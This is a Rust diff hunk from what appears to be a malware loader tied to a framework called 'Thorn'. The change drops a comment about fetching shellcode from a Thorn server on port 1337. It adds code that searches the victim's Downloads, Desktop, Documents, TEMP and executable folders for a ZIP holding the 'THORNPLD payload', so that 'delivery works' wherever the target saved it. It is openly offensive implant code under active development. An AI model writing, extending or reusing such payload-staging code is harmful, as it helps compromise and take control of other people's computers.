@@ -28,20 +28,32 @@ fn main() {
         None => return,
     };
 
-    // Stage 2: Fetch shellcode from Thorn at runtime.
-    // Format: https://<thorn-host>:1337/api/shellcode/<id>
-    // Find the ZIP in %USERPROFILE%\Downloads
-    let downloads = match std::env::var("USERPROFILE") {
-        Ok(p) => std::path::PathBuf::from(p).join("Downloads"),
-        Err(_) => return,
-    };
+    // Find the ZIP containing the THORNPLD payload.
+    // Search common user-facing directories so delivery works regardless of
+    // where the target saved the archive.
+    let mut search_dirs: Vec<std::path::PathBuf> = Vec::new();
+    if let Ok(profile) = std::env::var("USERPROFILE") {
+        let base = std::path::PathBuf::from(&profile);
+        search_dirs.push(base.join("Downloads"));
+        search_dirs.push(base.join("Desktop"));
+        search_dirs.push(base.join("Documents"));
+    }
+    if let Ok(tmp) = std::env::var("TEMP") {
+        search_dirs.push(std::path::PathBuf::from(tmp));
+    }
+    // Also check the directory containing this executable
+    if let Ok(exe) = std::env::current_exe() {
+        if let Some(dir) = exe.parent() {
+            search_dirs.push(dir.to_path_buf());
+        }
+    }
 
-    let zip_path = match std::fs::read_dir(&downloads).ok().and_then(|entries| {
-        entries
-            .filter_map(|e| e.ok())
-            .map(|e| e.path())
-            .find(|p| p.extension().and_then(|x| x.to_str()) == Some("zip"))
-    }) {
+    let zip_path = search_dirs.iter()
+        .filter_map(|dir| std::fs::read_dir(dir).ok())
+        .flat_map(|entries| entries.filter_map(|e| e.ok()).map(|e| e.path()))
+        .find(|p| p.extension().and_then(|x| x.to_str()) == Some("zip"));
+
+    let zip_path = match zip_path {
         Some(p) => p,
         None => return,
     };
